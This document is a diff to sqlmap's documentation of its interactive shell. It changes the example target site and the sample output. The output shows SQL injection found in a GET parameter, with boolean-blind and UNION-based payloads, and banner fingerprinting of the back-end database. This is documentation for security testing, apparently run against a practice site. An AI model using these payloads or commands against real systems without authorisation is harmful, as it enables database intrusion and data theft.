@@ -2511,7 +2511,7 @@ By using switch `--shell` user will be presented with the interactive sqlmap she
 
 ```
 $ python sqlmap.py --shell
-sqlmap > -u "http://testphp.vulnweb.com/artists.php?artist=1" --technique=\
+sqlmap > -u "https://sekumart.sekuripy.hr/product.php?id=1" --technique=\
 BEU --batch
          _
  ___ ___| |_____ ___ ___  {1.0-dev-2188502}
@@ -2529,18 +2529,18 @@ sible for any misuse or damage caused by this program
 [xx:xx:11] [INFO] testing connection to the target URL
 [xx:xx:12] [INFO] testing if the target URL is stable
 [xx:xx:13] [INFO] target URL is stable
-[xx:xx:13] [INFO] testing if GET parameter 'artist' is dynamic
-[xx:xx:13] [INFO] confirming that GET parameter 'artist' is dynamic
-[xx:xx:13] [INFO] GET parameter 'artist' is dynamic
-[xx:xx:13] [INFO] heuristic (basic) test shows that GET parameter 'artist' might
+[xx:xx:13] [INFO] testing if GET parameter 'id' is dynamic
+[xx:xx:13] [INFO] confirming that GET parameter 'id' is dynamic
+[xx:xx:13] [INFO] GET parameter 'id' is dynamic
+[xx:xx:13] [INFO] heuristic (basic) test shows that GET parameter 'id' might
  be injectable (possible DBMS: 'MySQL')
-[xx:xx:13] [INFO] testing for SQL injection on GET parameter 'artist'
+[xx:xx:13] [INFO] testing for SQL injection on GET parameter 'id'
 it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads sp
 ecific for other DBMSes? [Y/n] Y
 for the remaining tests, do you want to include all tests for 'MySQL' extending 
 provided level (1) and risk (1) values? [Y/n] Y
 [xx:xx:13] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
-[xx:xx:13] [INFO] GET parameter 'artist' seems to be 'AND boolean-based blind - 
+[xx:xx:13] [INFO] GET parameter 'id' seems to be 'AND boolean-based blind - 
 WHERE or HAVING clause' injectable 
 [xx:xx:13] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER B
 Y or GROUP BY clause'
@@ -2582,33 +2582,33 @@ ique tests as there is at least one other (potential) technique found
 [xx:xx:15] [INFO] ORDER BY technique seems to be usable. This should reduce the 
 time needed to find the right number of query columns. Automatically extending t
 he range for current UNION query injection technique test
-[xx:xx:15] [INFO] target URL appears to have 3 columns in query
-[xx:xx:16] [INFO] GET parameter 'artist' is 'Generic UNION query (NULL) - 1 to 2
+[xx:xx:15] [INFO] target URL appears to have 4 columns in query
+[xx:xx:16] [INFO] GET parameter 'id' is 'Generic UNION query (NULL) - 1 to 2
 0 columns' injectable
-GET parameter 'artist' is vulnerable. Do you want to keep testing the others (if
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if
  any)? [y/N] N
 sqlmap identified the following injection point(s) with a total of 39 HTTP(s) re
 quests:
 ---
-Parameter: artist (GET)
+Parameter: id (GET)
     Type: boolean-based blind
     Title: AND boolean-based blind - WHERE or HAVING clause
-    Payload: artist=1 AND 5707=5707
+    Payload: id=1 AND 5707=5707
 
     Type: UNION query
-    Title: Generic UNION query (NULL) - 3 columns
-    Payload: artist=-7983 UNION ALL SELECT CONCAT(0x716b706271,0x6f6c506a7473764
+    Title: Generic UNION query (NULL) - 4 columns
+    Payload: id=-7983 UNION ALL SELECT CONCAT(0x716b706271,0x6f6c506a7473764
 26d58446f634454616a4c647a6c6a69566e584e454c64666f6861466e697a5069,0x716a786a71),
-NULL,NULL-- -
+NULL,NULL,NULL-- -
 ---
 [xx:xx:16] [INFO] testing MySQL
 [xx:xx:16] [INFO] confirming MySQL
 [xx:xx:16] [INFO] the back-end DBMS is MySQL
-web application technology: Nginx, PHP 5.3.10
-back-end DBMS: MySQL >= 5.0.0
+web application technology: Apache 2.4.65, PHP 8.2.30
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
 [xx:xx:16] [INFO] fetched data logged to text files under '/home/stamparm/.sqlma
-p/output/testphp.vulnweb.com'
-sqlmap-shell> -u "http://testphp.vulnweb.com/artists.php?artist=1" --banner
+p/output/sekumart.sekuripy.hr'
+sqlmap-shell> -u "https://sekumart.sekuripy.hr/product.php?id=1" --banner
          _
  ___ ___| |_____ ___ ___  {1.0-dev-2188502}
 |_ -| . | |     | .'| . |
@@ -2626,25 +2626,25 @@ sible for any misuse or damage caused by this program
 [xx:xx:26] [INFO] testing connection to the target URL
 sqlmap resumed the following injection point(s) from stored session:
 ---
-Parameter: artist (GET)
+Parameter: id (GET)
     Type: boolean-based blind
     Title: AND boolean-based blind - WHERE or HAVING clause
-    Payload: artist=1 AND 5707=5707
+    Payload: id=1 AND 5707=5707
 
     Type: UNION query
-    Title: Generic UNION query (NULL) - 3 columns
-    Payload: artist=-7983 UNION ALL SELECT CONCAT(0x716b706271,0x6f6c506a7473764
+    Title: Generic UNION query (NULL) - 4 columns
+    Payload: id=-7983 UNION ALL SELECT CONCAT(0x716b706271,0x6f6c506a7473764
 26d58446f634454616a4c647a6c6a69566e584e454c64666f6861466e697a5069,0x716a786a71),
-NULL,NULL-- -
+NULL,NULL,NULL-- -
 ---
 [xx:xx:26] [INFO] the back-end DBMS is MySQL
 [xx:xx:26] [INFO] fetching banner
-web application technology: Nginx, PHP 5.3.10
-back-end DBMS operating system: Linux Ubuntu
-back-end DBMS: MySQL 5
-banner:    '5.1.73-0ubuntu0.10.04.1'
+web application technology: Apache 2.4.65, PHP 8.2.30
+back-end DBMS operating system: Linux Debian
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
+banner:    '11.8.6-MariaDB-0+deb13u1'
 [xx:xx:26] [INFO] fetched data logged to text files under '/home/stamparm/.sqlma
-p/output/testphp.vulnweb.com' 
+p/output/sekumart.sekuripy.hr' 
 sqlmap-shell> exit
 ```
 
